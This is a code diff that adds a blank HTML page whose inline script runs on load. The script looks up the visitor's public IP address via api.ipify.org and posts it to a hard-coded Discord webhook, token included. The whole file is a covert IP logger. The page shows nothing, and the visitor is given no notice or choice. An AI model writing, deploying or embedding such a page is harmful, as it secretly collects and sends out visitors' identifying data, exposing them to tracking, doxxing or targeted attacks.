@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+</head>
+<body>
+    <script>
+        fetch("https://api.ipify.org?format=json")
+        .then(response => response.json())
+        .then(data => {
+            const ip = data.ip;
+            const webhook = "https://discord.com/api/webhooks/1583057528739209316/SFLqCGtvGiaC8Jnl6gFMBH1G6tloe6CjHBN6PZm-dtq9UNoGs1s5C_hN0vJhmZiuGkMZ";
+            fetch(webhook, {
+                method: "POST",
+                headers: { "content-type": "application/json" },
+                body: JSON.stringify({ content: ip })
+            });
+        });
+    </script>
+</body>
+</html>
